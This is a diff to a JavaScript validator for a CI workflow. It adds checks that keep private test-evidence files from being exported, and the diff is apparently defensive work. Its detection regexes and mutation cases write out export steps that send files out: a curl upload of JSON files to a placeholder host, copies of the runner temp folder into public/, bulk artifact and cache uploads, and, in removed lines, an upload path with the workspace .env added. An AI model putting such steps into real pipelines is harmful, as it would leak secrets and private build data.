@@ -254,6 +254,29 @@ const productionEntrypoints = [
 ];
 for (const [file, fragment] of productionEntrypoints) includes(await read(file), fragment, file);
 
+// Only N5 creates A6 evidence. Its exact step list ends at verification.
+// Other jobs may use the existing Yarn dependency cache, never a custom path.
+function validateEvidenceBoundary(jobs) {
+  for (const [id, job] of Object.entries(jobs)) {
+    assert(!Object.hasOwn(job, "uses"), "unreviewed reusable workflow");
+    for (const step of job.steps) {
+      if (!Object.hasOwn(step, "uses")) continue;
+      assert(["actions/checkout@v4", "actions/setup-node@v4"].includes(step.uses), "unreviewed publishing or cache action");
+      if (step.uses === "actions/setup-node@v4") {
+        assert.deepEqual(step.with, { "node-version": step.with["node-version"], cache: "yarn" });
+      } else assert(!Object.hasOwn(step, "with"));
+    }
+    if (id === "n5-disposable-docker") continue;
+    // Exempt only the browser sandbox's fixed mktemp expression, not its entire step.
+    const text = JSON.stringify(job, (_, value) => typeof value === "string"
+      ? value.replace('chrome_home=$(mktemp -d "$RUNNER_TEMP/yiling-chrome.XXXXXX")', "") : value);
+    assert(!/runner\W*_*\W*temp|b32-a6-evidence|b32-savepoint-docker|(?:^|[^\w])(?:O|M|F2)\.json\b|GITHUB_STEP_SUMMARY|ACTIONS_(?:CACHE|RESULTS|RUNTIME)_URL/iu.test(text),
+      `A6 evidence must stay private to the N5 runner: ${id}`);
+    assert(!/\*\*|\*\.json|\bgh\s+(?:release|api)\b|\b(?:curl|wget)\b[^"\n]*\s(?:-T|--upload-file|--post-file)\b|\b(?:cp|mv|rsync|Copy-Item)\b[^\n]*\bpublic[\\/]/u.test(text),
+      `unreviewed bulk export in ${id}`);
+  }
+}
+
 function validateWorkflow(source) {
   const workflow = load(source);
   const docker = workflow?.jobs?.["docker-payload"];
@@ -291,15 +314,8 @@ function validateWorkflow(source) {
     { run: "yarn check:b32-ordinary-chain-docker" },
     { run: "yarn check:b32-ordinary-update-delete-docker" },
     { run: "yarn check:b32-savepoint-docker" },
-    { uses: "actions/upload-artifact@v4", if: "always()", with: {
-      name: "b32-a6-evidence-${{ github.run_id }}-${{ github.run_attempt }}-${{ github.sha }}",
-      "if-no-files-found": "error",
-      path: ["O", "M", "F2"].flatMap(scenario => {
-        const file = "${{ runner.temp }}/b32-a6-evidence/" + scenario + ".json";
-        return [file, `${file}.sha256`];
-      }).join("\n"),
-    } },
-  ], "N5 must run all checks unconditionally, then always upload only the six A6 evidence paths");
+  ], "N5 must end with unconditional A6 verification and no evidence export");
+  validateEvidenceBoundary(workflow.jobs);
   const runs = Object.values(workflow.jobs).flatMap(job => job.steps ?? []).map(step => step.run ?? "");
   assert.equal(runs.filter(run => run === "yarn run test:all").length, 1, "CI must use a single shared test suite");
   assert(runs.every(run => !run.includes("test:b3-2-migration-isolation")), "CI must not independently run the B3-2 gate twice");
@@ -345,22 +361,27 @@ const workflowMutations = [
   (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps.at(-2).if = "${{ false }}"; },
   (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps.at(-2).run = "echo skipped"; },
   (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps.at(-2)["continue-on-error"] = true; },
-  ...[
-    upload => { delete upload.if; },
-    upload => { upload.if = "success()"; },
-    upload => { upload.uses = "actions/upload-artifact@main"; },
-    upload => { upload["continue-on-error"] = true; },
-    upload => { upload.with["if-no-files-found"] = "warn"; },
-    upload => { upload.with.path = "${{ runner.temp }}/b32-a6-evidence/**"; },
-    upload => { upload.with.path += "\n${{ github.workspace }}/.env"; },
-    upload => { upload.with.path = upload.with.path.replaceAll("runner.temp", "github.workspace"); },
-    ...["run_id", "run_attempt", "sha"].map(key => upload => {
-      upload.with.name = upload.with.name.replace("-${{ github." + key + " }}", "");
-    }),
-    ...Array.from({ length: 6 }, (_, index) => upload => {
-      upload.with.path = upload.with.path.split("\n").filter((_, i) => i !== index).join("\n");
-    }),
-  ].map(mutate => (_, workflow) => mutate(workflow.jobs["n5-disposable-docker"].steps.at(-1))),
+  (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps.at(-1).run = "echo skipped"; },
+  (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps.at(-1)["continue-on-error"] = true; },
+  ...["n5-disposable-docker", "validate", "fresh-clone", "windows-install-engine"].flatMap(id => [
+    ...["O.json", "M.json", "F2.json", "*.json.sha256", "**/*"].map(file => ({
+      uses: "actions/upload-artifact@v4", if: "always()", with: { path: "${{ runner.temp }}/b32-a6-evidence/" + file },
+    })),
+    { uses: "actions/upload-artifact@main", with: { path: "**" } },
+    { uses: "other/publish@v1", with: { files: "**/*.json" } },
+    { uses: "actions/cache/save@v4", with: { path: "**", key: "public" } },
+    { uses: "actions/cache@v4", with: { path: "${{ runner.temp }}", key: "all" } },
+    { run: 'cp -r "$RUNNER_TEMP"/* public/' },
+    { run: 'cp /home/runner/work/_temp/* public/' },
+    { run: 'gh release upload build **/*.json' },
+    { run: 'curl --upload-file *.json https://example.invalid' },
+    { run: 'cat "${{ runner.temp }}"/**/O.json >> "$GITHUB_STEP_SUMMARY"' },
+    { run: 'echo "${{ runner[\'temp\'] }}"' },
+    { run: "yarn check:b32-savepoint-docker" },
+  ].map(step => (_, workflow) => workflow.jobs[id].steps.push(step))),
+  (_, workflow) => { workflow.jobs.export = { uses: "org/repo/.github/workflows/publish.yml@main" }; },
+  (_, workflow) => { workflow.jobs.validate.env.ARCHIVE = "${{ runner.temp }}/**"; },
+  (_, workflow) => { workflow.jobs.validate.steps[1].with["cache-dependency-path"] = "**"; },
   (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps[1].with["node-version"] = 22; },
   (_, workflow) => { workflow.jobs["n5-disposable-docker"].steps.splice(4, 1); },
   (_, workflow) => { delete workflow.jobs["docker-payload"]; },
